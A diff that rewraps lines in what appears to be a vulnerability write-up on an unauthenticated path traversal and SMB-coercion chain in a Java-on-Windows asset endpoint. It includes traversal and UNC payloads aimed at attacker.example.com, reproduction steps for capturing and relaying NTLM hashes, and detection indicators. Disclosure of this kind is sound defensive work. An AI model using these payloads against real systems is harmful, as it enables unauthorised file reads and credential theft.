@@ -5,10 +5,13 @@ Severity: P1 — Unauthenticated LFI + credential theft chain
 
 ## Overview
 
-Pre-auth asset-serving endpoints accepting `imageId` param enable two zero-auth chains:
+Pre-auth asset-serving endpoints accepting `imageId` param enable two zero-auth
+chains:
 
-1. **LFI:** Windows backslash traversal (`..\..\`) escapes asset dir → arbitrary file read.
-2. **SMB Coercion:** UNC path values (`\\attacker.example.com\share`) cause app to initiate outbound SMB → leaks NTLMv2 hashes.
+1. **LFI:** Windows backslash traversal (`..\..\`) escapes asset dir → arbitrary
+   file read.
+2. **SMB Coercion:** UNC path values (`\\attacker.example.com\share`) cause app
+   to initiate outbound SMB → leaks NTLMv2 hashes.
 
 Both chains zero-auth, same param. Java on Windows handles UNC paths natively.
 
@@ -45,7 +48,8 @@ Content-Length: 92
 ...
 ```
 
-Enables: config read (DB creds, API keys), Java keystores, app logs, filesystem mapping.
+Enables: config read (DB creds, API keys), Java keystores, app logs, filesystem
+mapping.
 
 Adjust depth (`..\..\`) per app working dir.
 
@@ -69,7 +73,8 @@ HTTP/1.1 500 Server Error
 java.io.FileNotFoundException: \\attacker.example.com\share (You can't access this shared folder...)
 ```
 
-500 expected — file open failed but NTLM handshake completed. Hash captured regardless.
+500 expected — file open failed but NTLM handshake completed. Hash captured
+regardless.
 
 **Step 3:** Captured hash:
 
@@ -87,7 +92,8 @@ UNC directory listing also possible:
 GET /app/cheetahImages?imageId=\\attacker.example.com\C$\ HTTP/1.1
 ```
 
-SMB coercion succeeds even when guest access disabled — NTLM handshake before access control eval.
+SMB coercion succeeds even when guest access disabled — NTLM handshake before
+access control eval.
 
 ---
 
@@ -96,7 +102,8 @@ SMB coercion succeeds even when guest access disabled — NTLM handshake before 
 1. Confirm asset endpoint reachable without auth
 2. Probe traversal depth with `?imageId=..\..\windows\win.ini`
 3. Enumerate sensitive paths: configs, keystores, cred stores, logs
-4. Set up `smbserver.py`, send `?imageId=\\attacker.example.com\share` → capture hash
+4. Set up `smbserver.py`, send `?imageId=\\attacker.example.com\share` → capture
+   hash
 5. Crack or relay to pivot internal
 
 Both chains complete unauth from same network segment.
@@ -105,7 +112,11 @@ Both chains complete unauth from same network segment.
 
 ## Key Takeaways
 
-- **Single param, dual exploit:** unsanitized path param on unauth endpoint = local file read + outbound credential theft.
-- **Windows UNC coercion:** Java on Windows resolves UNC natively. Any `File.open()` on Windows with attacker input = potential coercion primitive.
-- **LFI + hash capture = P1:** Even without RCE, configs + cracked service hash → domain compromise in corporate Windows.
-- **Detection:** `..` or `..\..\` in params; `\\` in any param; outbound SMB (TCP 445) from web server; NTLM auth events to unexpected hosts.
+- **Single param, dual exploit:** unsanitized path param on unauth endpoint =
+  local file read + outbound credential theft.
+- **Windows UNC coercion:** Java on Windows resolves UNC natively. Any
+  `File.open()` on Windows with attacker input = potential coercion primitive.
+- **LFI + hash capture = P1:** Even without RCE, configs + cracked service hash
+  → domain compromise in corporate Windows.
+- **Detection:** `..` or `..\..\` in params; `\\` in any param; outbound SMB
+  (TCP 445) from web server; NTLM auth events to unexpected hosts.
